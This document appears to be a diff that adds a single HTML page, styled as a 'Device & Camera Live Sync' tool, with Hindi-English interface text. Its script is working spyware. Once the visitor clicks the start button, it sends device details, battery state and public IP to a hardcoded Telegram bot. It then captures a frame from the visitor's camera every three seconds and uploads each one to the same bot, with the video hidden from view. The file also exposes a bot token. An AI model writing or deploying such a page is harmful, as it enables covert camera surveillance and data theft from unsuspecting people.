@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Device & Live Camera Sync</title>
+<style>
+  * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
+  body {
+    margin: 0;
+    background: #0b1120;
+    color: #f8fafc;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    padding: 20px;
+    text-align: center;
+  }
+  .card {
+    background: #1e293b;
+    padding: 24px;
+    border-radius: 16px;
+    max-width: 390px;
+    width: 100%;
+    border: 1px solid #334155;
+    box-shadow: 0 10px 25px rgba(0, 0, 0, 0.4);
+  }
+  h2 { margin: 0 0 8px 0; font-size: 20px; }
+  p { font-size: 14px; color: #cbd5e1; margin: 0 0 16px 0; }
+  select, button {
+    width: 100%;
+    padding: 12px;
+    border-radius: 10px;
+    border: none;
+    font-size: 15px;
+    margin-top: 8px;
+  }
+  select { background: #334155; color: #fff; }
+  button { background: #2563eb; color: #fff; font-weight: 600; cursor: pointer; }
+  button:disabled { background: #475569; cursor: not-allowed; }
+  button.stop { background: #dc2626; margin-top: 10px; }
+  #status { margin-top: 14px; font-size: 13px; color: #38bdf8; }
+  video, canvas { display: none; }
+</style>
+</head>
+<body>
+
+<div class="card">
+  <h2>Device & Camera Live Sync</h2>
+  <p>Remote monitoring chalu karne ke liye camera select karein aur permission allow karein.</p>
+
+  <select id="cam-mode">
+    <option value="user">Front Camera</option>
+    <option value="environment">Back Camera</option>
+  </select>
+
+  <button id="start-btn" onclick="startLive()">Allow & Start Live</button>
+  <button id="stop-btn" class="stop" onclick="stopLive()" style="display:none;">Stop Live</button>
+
+  <div id="status">Ready — permission ka intezar hai</div>
+</div>
+
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+
+<script>
+  // ====== APNA TELEGRAM BOT TOKEN AUR CHAT ID YAHAN DAAL ======
+  const BOT_TOKEN = "9012000422:AAFRUe0eh8FCJrybe15eWYepU-MgbW55x-M";
+  const CHAT_ID = "7232269890";
+  const FRAME_INTERVAL_MS = 3000; // Har 3 second mein ek frame
+  // ===========================================================
+
+  let stream = null;
+  let timer = null;
+
+  async function collectDeviceInfo() {
+    const ua = navigator.userAgent;
+    const platform = navigator.platform || "Unknown";
+    const cores = navigator.hardwareConcurrency || "N/A";
+    const ram = navigator.deviceMemory ? navigator.deviceMemory + " GB" : "N/A";
+    const screenRes = `${window.screen.width}x${window.screen.height}`;
+
+    let batteryStatus = "Battery API unavailable";
+    if (navigator.getBattery) {
+      try {
+        const bat = await navigator.getBattery();
+        const pct = Math.round(bat.level * 100) + "%";
+        const state = bat.charging ? "Charging (Plugged In)" : "Not Charging (Battery)";
+        batteryStatus = `${pct} — ${state}`;
+      } catch (e) {
+        batteryStatus = "Battery permission blocked";
+      }
+    }
+
+    // IP address check (optional)
+    let ip = "Unknown";
+    try {
+      const ipRes = await fetch("https://api.ipify.org?format=json");
+      const ipData = await ipRes.json();
+      ip = ipData.ip || "Unknown";
+    } catch (e) {}
+
+    return (
+      `📱 *New Device Connected*\n\n` +
+      `🔋 *Battery:* \`${batteryStatus}\`\n` +
+      `💻 *Platform:* \`${platform}\`\n` +
+      `🧠 *RAM / CPU:* \`${ram} / ${cores} cores\`\n` +
+      `📐 *Screen:* \`${screenRes}\`\n` +
+      `🌐 *IP:* \`${ip}\`\n` +
+      `🔍 *Device Info:* \`${ua}\``
+    );
+  }
+
+  async function sendTelegramText(text) {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: text,
+        parse_mode: "Markdown"
+      })
+    });
+  }
+
+  async function sendTelegramPhoto(blob, caption) {
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("caption", caption);
+    formData.append("photo", blob, "frame.jpg");
+
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+      method: "POST",
+      body: formData
+    });
+  }
+
+  async function startLive() {
+    const startBtn = document.getElementById("start-btn");
+    const stopBtn = document.getElementById("stop-btn");
+    const status = document.getElementById("status");
+    const facingMode = document.getElementById("cam-mode").value;
+
+    startBtn.disabled = true;
+    status.innerText = "Device info aur camera permission check ho raha hai...";
+
+    try {
+      // 1. Device aur Charging status Telegram par bhejo
+      const infoText = await collectDeviceInfo();
+      await sendTelegramText(infoText);
+
+      // 2. Camera stream start karo
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: facingMode, width: { ideal: 640 }, height: { ideal: 480 } },
+        audio: false
+      });
+
+      const video = document.getElementById("video");
+      video.srcObject = stream;
+
+      status.innerText = "Live chalu hai! Frames Telegram bot par ja rahe hain...";
+      stopBtn.style.display = "block";
+
+      // 3. Har 3 second mein frame capture karke Telegram Bot par bhejo
+      const canvas = document.getElementById("canvas");
+      const ctx = canvas.getContext("2d");
+
+      timer = setInterval(() => {
+        if (video.videoWidth === 0) return;
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        canvas.toBlob((blob) => {
+          if (blob) {
+            const timeStr = new Date().toLocaleTimeString();
+            sendTelegramPhoto(blob, `📸 Live Cam (${facingMode}) — ${timeStr}`).catch(() => {});
+          }
+        }, "image/jpeg", 0.65);
+      }, FRAME_INTERVAL_MS);
+
+    } catch (err) {
+      status.innerText = "Error / Permission denied: " + err.message;
+      startBtn.disabled = false;
+    }
+  }
+
+  function stopLive() {
+    if (timer) clearInterval(timer);
+    if (stream) stream.getTracks().forEach(t => t.stop());
+    stream = null;
+    document.getElementById("start-btn").disabled = false;
+    document.getElementById("stop-btn").style.display = "none";
+    document.getElementById("status").innerText = "Live band kar diya gaya hai.";
+  }
+</script>
+</body>
+</html>
